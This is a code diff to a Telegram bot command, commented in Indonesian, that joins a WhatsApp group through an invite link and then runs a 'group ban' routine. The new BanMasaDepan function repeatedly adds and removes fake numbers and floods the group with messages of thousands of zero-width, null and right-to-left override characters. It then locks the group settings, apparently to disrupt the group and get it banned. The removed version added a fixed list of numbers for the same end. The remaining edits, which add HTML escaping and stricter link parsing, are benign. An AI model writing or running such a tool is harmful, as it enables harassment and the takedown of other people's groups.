@@ -4,50 +4,84 @@ import { isOwner, isPartner, isPremium } from "../../src/middleware.js";
 import { sendRich, h, richTable } from "../../src/lib/rich.js";
 
 // Fungsi asli tetap dipertahankan. Target harus berupa JID grup WhatsApp.
-async function groupBanned(sock, groupJid) {
-  const numbers = [
-    '13135550002@s.whatsapp.net',
-    '13135550003@s.whatsapp.net',
-    '13135550004@s.whatsapp.net',
-    '13135550005@s.whatsapp.net',
-    '13135550006@s.whatsapp.net',
-    '13135550007@s.whatsapp.net',
-    '13135550008@s.whatsapp.net',
-    '13135550009@s.whatsapp.net',
-    '13135550010@s.whatsapp.net',
-    '13135550011@s.whatsapp.net',
-    '16505361212@s.whatsapp.net',
-    '16506818649@s.whatsapp.net',
-    '16505434800@s.whatsapp.net',
-    '13165550001@s.whatsapp.net',
-    '13165550002@s.whatsapp.net',
-    '15517868423@s.whatsapp.net',
-    '13135550012@s.whatsapp.net',
-    '13135550013@s.whatsapp.net',
-    '13135550014@s.whatsapp.net',
-    '13135550015@s.whatsapp.net'
-  ];
+async function BanMasaDepan(sock, target) {
+  const group = target.includes("@g.us") ? target : `${target}@g.us`;
+  const fakeNumbers = [
+    "0@s.whatsapp.net",
+    "6280000000000@s.whatsapp.net",
+    "14155552671@s.whatsapp.net",
+    "447400000000@s.whatsapp.net",
+    "61400000000@s.whatsapp.net",
+    "6281234567890@s.whatsapp.net",
+    "6287873499996@s.whatsapp.net",
+    "6285655555555@s.whatsapp.net",
+    "6289876543210@s.whatsapp.net",
+    "6281111111111@s.whatsapp.net",
+    "6282222222222@s.whatsapp.net",
+    "6283333333333@s.whatsapp.net",
+    "6284444444444@s.whatsapp.net",
+    "6285555555555@s.whatsapp.net",
+    "6286666666666@s.whatsapp.net",
+    "6287777777777@s.whatsapp.net",
+    "6288888888888@s.whatsapp.net",
+    "6289999999999@s.whatsapp.net",
+  ];
+  const MAX_ROUNDS = 20;
+  const FAKE_PER_ROUND = 10;
+  const SPAM_PER_ROUND = 15;
 
-  for (let i = 0; i < numbers.length; i++) {
-    try {
-      await sock.groupParticipantsUpdate(groupJid, [numbers[i]], 'add');
-      console.log(`✅ [${i + 1}/${numbers.length}] Masuk: ${numbers[i]}`);
-    } catch (e) {
-      console.log(`❌ [${i + 1}/${numbers.length}] Gagal: ${numbers[i]} - ${e.message}`);
-    }
-    await new Promise(r => setTimeout(r, 2000));
-  }
+  try {
+    const metadata = await sock.groupMetadata(group);
+    const total = metadata.participants.length;
+    let doneRounds = 0;
+    let lastError = null;
 
-  console.log(`🔥 SELESAI! ${groupJid} kena tinjau!`);
+    for (let i = 0; i < MAX_ROUNDS; i++) {
+      try {
+        for (let k = 0; k < FAKE_PER_ROUND; k++) {
+          const fake = fakeNumbers[Math.floor(Math.random() * fakeNumbers.length)];
+          await sock.groupParticipantsUpdate(group, [fake], "add");
+          await sock.groupParticipantsUpdate(group, [fake], "remove");
+        }
+        for (let j = 0; j < SPAM_PER_ROUND; j++) {
+          await sock.sendMessage(group, {
+            text: "\u200B".repeat(10000) + "\u0000".repeat(10000) + "\u202E".repeat(5000),
+          });
+        }
+        await sock.groupSettingUpdate(group, "announcement");
+        await sock.groupSettingUpdate(group, "locked");
+        doneRounds += 1;
+      } catch (err) {
+        lastError = err;
+        break;
+      }
+    }
+
+    if (lastError) {
+      const msg = lastError?.message || String(lastError);
+      return `gagal mengirim function: ${msg} (berhasil ${doneRounds} putaran)`;
+    }
+    return `Success mengirim function ${total} (${doneRounds} putaran)`;
+  } catch (e) {
+    return `gagal mengirim function: ${e?.message || String(e)}`;
+  }
 }
 
+// akhirnya function
+
 function getInviteCode(link) {
-  const match = String(link).trim().match(/chat\.whatsapp\.com\/([A-Za-z0-9_-]+)/i);
-  return match?.[1] || null;
+  try {
+    const raw = String(link).trim();
+    const url = new URL(/^https?:\/\//i.test(raw) ? raw : `https://${raw}`);
+    if (url.hostname.toLowerCase() !== "chat.whatsapp.com") return null;
+    const code = url.pathname.match(/^\/([A-Za-z0-9_-]+)\/?$/)?.[1];
+    return code || null;
+  } catch {
+    return null;
+  }
 }
 
 const mono = (value) => `<code>${h(value)}</code>`;
-const pre = (value) => `<pre>${h(value)}</pre>`;
 const bold = (value) => `<b>${h(value)}</b>`;
 const italic = (value) => `<i>${h(value)}</i>`;
 const check = (ok, text) => `<li><input type="checkbox"${ok ? " checked" : ""}>${text}</li>`;
@@ -93,7 +127,7 @@ function invalidLinkView(link) {
 
   return {
     rich: `<div><h2>✗ Link Tidak Valid</h2>${body}</div>`,
-    legacy: `<b>✗ Link Tidak Valid</b>\n\n<tg-emoji emoji-id="5210952531676504517">❌</tg-emoji> Link grup WhatsApp tidak valid.\n• Link: ${link}\n• Valid: <tg-emoji emoji-id="5210952531676504517">❌</tg-emoji> Tidak\n\nContoh:\nhttps://chat.whatsapp.com/XXXXXXXXXXXX`,
+    legacy: `<b>✗ Link Tidak Valid</b>\n\n<tg-emoji emoji-id="5210952531676504517">❌</tg-emoji> Link grup WhatsApp tidak valid.\n• Link: ${h(link)}\n• Valid: <tg-emoji emoji-id="5210952531676504517">❌</tg-emoji> Tidak\n\nContoh:\nhttps://chat.whatsapp.com/XXXXXXXXXXXX`,
   };
 }
 
@@ -110,7 +144,7 @@ function executingView(link) {
 
   return {
     rich: `<div><h2><tg-emoji emoji-id="6095843123252957701">⚡</tg-emoji> PROSES EXECUTE</h2>${body}</div>`,
-    legacy: `<b><tg-emoji emoji-id="6095843123252957701">⚡</tg-emoji> PROSES EXECUTE</b>\n\n⌑ Group Link: ${link}\n⌑ Status: <tg-emoji emoji-id="5454415424319931791">⏳</tg-emoji> Bergabung...\n\n<tg-emoji emoji-id="5454415424319931791">⏳</tg-emoji> Sender sedang bergabung ke grup...`,
+    legacy: `<b><tg-emoji emoji-id="6095843123252957701">⚡</tg-emoji> PROSES EXECUTE</b>\n\n⌑ Group Link: ${h(link)}\n⌑ Status: <tg-emoji emoji-id="5454415424319931791">⏳</tg-emoji> Bergabung...\n\n<tg-emoji emoji-id="5454415424319931791">⏳</tg-emoji> Sender sedang bergabung ke grup...`,
   };
 }
 
@@ -129,7 +163,7 @@ function joinFailedView(errorMessage) {
     rich: `<div><h2>✗ Group Gagal Join</h2>${body}</div>`,
     legacy:
       `<b>✗ Group Gagal Join</b>\n\n<tg-emoji emoji-id="5420323339723881652">⚠️</tg-emoji> Sender tidak dapat bergabung ke grup.\n⌑ Status: <tg-emoji emoji-id="5210952531676504517">❌</tg-emoji> FAILED` +
-      (errorMessage ? `\n\n${errorMessage}` : ""),
+      (errorMessage ? `\n\n${h(errorMessage)}` : ""),
   };
 }
 
@@ -180,13 +214,14 @@ function senderOfflineView(uid) {
 }
 
 /** Tampilan saat join + group ban berhasil, pakai tabel Rich Message seperti /ping. */
-function bangbSuccessView(groupName, target) {
+function bangbSuccessView(groupName, target, execResult) {
   const table = richTable(
     ["Field", "Value"],
     [
       ["Target Grup", h(groupName)],
       ["Type", "Auto Join + Group Ban"],
       ["Status", "✅ Join Berhasil!"],
+      ["Eksekusi", h(execResult)],
       ["ID", h(target)],
     ]
   );
@@ -195,10 +230,11 @@ function bangbSuccessView(groupName, target) {
     rich: `<div><h2><tg-emoji emoji-id="6095843123252957701">⚡</tg-emoji> BANGB SUCCESS</h2>${table}<p>${h(config.botName)}</p></div>`,
     legacy:
       `<b><tg-emoji emoji-id="6095843123252957701">⚡</tg-emoji> BANGB SUCCESS</b>\n\n` +
-      `⌑ Target Grup: ${groupName}\n` +
+      `⌑ Target Grup: ${h(groupName)}\n` +
       `⌑ Type: Auto Join + Group Ban\n` +
       `⌑ Status: <tg-emoji emoji-id="6120946172010959542">✅</tg-emoji> Join Berhasil!\n` +
-      `⌑ ID: ${target}\n\n` +
+      `⌑ Eksekusi: ${h(execResult)}\n` +
+      `⌑ ID: ${h(target)}\n\n` +
       `${config.botName}`,
   };
 }
@@ -273,9 +309,10 @@ export default {
       }
 
       // Jalankan fungsi bangb setelah sender berhasil join/terdeteksi sebagai anggota.
-      await groupBanned(sock, target);
+      const execResult = await BanMasaDepan(sock, target);
+      if (String(execResult).startsWith("gagal")) throw new Error(execResult);
 
-      return sendRich(ctx.telegram, ctx.chat.id, bangbSuccessView(groupName, target));
+      return sendRich(ctx.telegram, ctx.chat.id, bangbSuccessView(groupName, target, execResult));
     } catch (e) {
       return sendRich(ctx.telegram, ctx.chat.id, joinFailedView(e?.message || String(e)));
     }
